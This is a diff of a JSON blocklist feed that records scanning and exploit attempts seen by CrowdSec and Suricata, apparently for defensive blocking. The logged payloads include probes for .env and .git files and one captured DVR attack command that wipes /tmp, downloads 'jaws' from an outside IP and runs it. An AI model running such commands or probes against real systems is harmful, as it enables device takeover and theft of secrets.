@@ -1,34 +1,13 @@
 {
-  "generated_at": "2026-12-23T13:00:00Z",
+  "generated_at": "2026-12-24T01:00:00Z",
   "ttl_days": 7,
   "scope": "all",
   "counts": {
-    "total": 186,
-    "v4": 180,
-    "v6": 6
+    "total": 191,
+    "v4": 186,
+    "v6": 5
   },
   "items": [
-    {
-      "ip": "135.233.115.176",
-      "family": "v4",
-      "first_seen": "2026-12-17T00:00:00Z",
-      "last_seen": "2026-12-17T00:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "135.232.0.0/14",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /actuator/health"
-      ]
-    },
     {
       "ip": "162.243.70.178",
       "family": "v4",
@@ -45,115 +24,6 @@
       "asn_prefix": "162.243.0.0/17",
       "payloads": [
         "POST /wp-json/batch/v1"
-      ]
-    },
-    {
-      "ip": "66.132.224.250",
-      "family": "v4",
-      "first_seen": "2026-12-16T20:00:00Z",
-      "last_seen": "2026-12-16T20:00:00Z",
-      "scenarios": [
-        "crowdsec/http-bad-user-agent"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "398324",
-      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
-      "asn_prefix": "66.132.224.0/24",
-      "payloads": [
-        "GET /",
-        "GET /debug/pprof/"
-      ]
-    },
-    {
-      "ip": "4.150.200.23",
-      "family": "v4",
-      "first_seen": "2026-12-16T13:00:00Z",
-      "last_seen": "2026-12-16T13:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "4.144.0.0/12",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /owa/auth/logon.aspx"
-      ]
-    },
-    {
-      "ip": "146.190.148.94",
-      "family": "v4",
-      "first_seen": "2026-12-16T17:00:00Z",
-      "last_seen": "2026-12-16T17:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA TLS invalid SNI length"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "146.190.128.0/19"
-    },
-    {
-      "ip": "2a06:4880:c000:0000:0000:0000:0000:00e3",
-      "family": "v6",
-      "first_seen": "2026-12-16T15:00:00Z",
-      "last_seen": "2026-12-16T15:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA IKE invalid proposal"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "211298",
-      "asn_name": "DRIFTNET Driftnet Ltd",
-      "asn_prefix": "2a06:4880::/32"
-    },
-    {
-      "ip": "85.195.255.208",
-      "family": "v4",
-      "first_seen": "2026-12-16T13:00:00Z",
-      "last_seen": "2026-12-16T13:00:00Z",
-      "scenarios": [
-        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "13030",
-      "asn_name": "INIT7 Init7 (Switzerland) Ltd.",
-      "asn_prefix": "85.195.240.0/20",
-      "payloads": [
-        "GET /identity"
-      ]
-    },
-    {
-      "ip": "20.163.38.21",
-      "family": "v4",
-      "first_seen": "2026-12-16T20:00:00Z",
-      "last_seen": "2026-12-16T20:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "20.160.0.0/12",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /hudson"
       ]
     },
     {
@@ -3546,7 +3416,7 @@
       "ip": "20.226.33.237",
       "family": "v4",
       "first_seen": "2026-12-23T09:00:00Z",
-      "last_seen": "2026-12-23T09:00:00Z",
+      "last_seen": "2026-12-23T19:00:00Z",
       "scenarios": [
         "crowdsec/http-probing"
       ],
@@ -3570,7 +3440,11 @@
         "GET /2P.update.php",
         "GET /admin.php/donate.php",
         "GET /chosen.php",
-        "GET /dev.php"
+        "GET /dev.php",
+        "GET /tempe.php",
+        "GET /pri.php",
+        "GET /czq.php",
+        "GET /pxx.php"
       ]
     },
     {
@@ -3723,6 +3597,251 @@
       "asn_prefix": "188.148.0.0/14",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "171.244.25.37",
+      "family": "v4",
+      "first_seen": "2026-12-23T19:00:00Z",
+      "last_seen": "2026-12-23T19:00:00Z",
+      "scenarios": [
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "7552",
+      "asn_prefix": "171.244.0.0/16",
+      "payloads": [
+        "GET /owa/auth/logon.aspx"
+      ]
+    },
+    {
+      "ip": "40.80.204.123",
+      "family": "v4",
+      "first_seen": "2026-12-23T18:00:00Z",
+      "last_seen": "2026-12-23T18:00:00Z",
+      "scenarios": [
+        "crowdsec/http-cve-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "40.80.0.0/12",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /developmentserver/metadatauploader"
+      ]
+    },
+    {
+      "ip": "34.44.9.11",
+      "family": "v4",
+      "first_seen": "2026-12-23T18:00:00Z",
+      "last_seen": "2026-12-23T18:00:00Z",
+      "scenarios": [
+        "crowdsec/http-admin-interface-probing",
+        "crowdsec/http-probing",
+        "crowdsec/http-sensitive-files",
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "396982",
+      "asn_name": "GOOGLE-CLOUD-PLATFORM - Google LLC",
+      "asn_prefix": "34.44.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ],
+      "payloads": [
+        "GET /administrator/.env",
+        "GET /phpinfo.php",
+        "GET /phpinfo",
+        "GET /info.php",
+        "GET /",
+        "GET /.git/config",
+        "GET /.env",
+        "GET /.env.local",
+        "GET /.env.production",
+        "GET /.env.staging",
+        "GET /.env.development",
+        "GET /.env.test",
+        "GET /.env.remote",
+        "GET /.env.bak",
+        "GET /.env.backup"
+      ]
+    },
+    {
+      "ip": "172.180.64.72",
+      "family": "v4",
+      "first_seen": "2026-12-23T17:00:00Z",
+      "last_seen": "2026-12-23T17:00:00Z",
+      "scenarios": [
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "172.160.0.0/11",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /owa/auth/x.js"
+      ]
+    },
+    {
+      "ip": "172.212.227.97",
+      "family": "v4",
+      "first_seen": "2026-12-24T00:00:00Z",
+      "last_seen": "2026-12-24T00:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "172.208.0.0/13",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /actuator/health"
+      ]
+    },
+    {
+      "ip": "36.33.245.183",
+      "family": "v4",
+      "first_seen": "2026-12-23T23:00:00Z",
+      "last_seen": "2026-12-23T23:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "140726",
+      "asn_name": "UNICOM-HEFEI-MAN - UNICOM AnHui province network",
+      "asn_prefix": "36.33.240.0/21",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "88.80.250.163",
+      "family": "v4",
+      "first_seen": "2026-12-23T22:00:00Z",
+      "last_seen": "2026-12-23T22:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "31127",
+      "asn_prefix": "88.80.224.0/19",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "45.9.156.209",
+      "family": "v4",
+      "first_seen": "2026-12-23T22:00:00Z",
+      "last_seen": "2026-12-23T22:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT MVPower DVR Shell UCE"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "211619",
+      "asn_name": "MAXKO MAXKO d.o.o.",
+      "asn_prefix": "45.9.156.0/24",
+      "payloads": [
+        "GET /shell?cd+/tmp;rm+-rf+*;wget+ 45.9.156.209/jaws;sh+/tmp/jaws"
+      ]
+    },
+    {
+      "ip": "20.65.219.59",
+      "family": "v4",
+      "first_seen": "2026-12-23T18:00:00Z",
+      "last_seen": "2026-12-23T18:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.64.0.0/10",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /druid/index.html"
+      ]
+    },
+    {
+      "ip": "185.20.133.112",
+      "family": "v4",
+      "first_seen": "2026-12-23T18:00:00Z",
+      "last_seen": "2026-12-23T18:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT TP-Link Archer AX21 Unauthenticated Command Injection Inbound (CVE-2023-1389)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "20895",
+      "asn_prefix": "185.20.132.0/23",
+      "payloads": [
+        "POST /cgi-bin/luci/;stok=/locale?form=country"
+      ]
+    },
+    {
+      "ip": "103.203.59.2",
+      "family": "v4",
+      "first_seen": "2026-12-23T17:00:00Z",
+      "last_seen": "2026-12-23T17:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "136180",
+      "asn_name": "IPIP-CN - Beijing Tiantexin Tech. Co., Ltd.",
+      "asn_prefix": "103.203.59.0/24",
+      "payloads": [
+        "GET /"
+      ]
+    },
+    {
+      "ip": "20.150.212.109",
+      "family": "v4",
+      "first_seen": "2026-12-24T00:00:00Z",
+      "last_seen": "2026-12-24T00:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA HTTP unable to match response to request"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.150.0.0/15",
+      "tags": [
+        "mwl:cloud=\"azure\""
       ]
     }
   ]
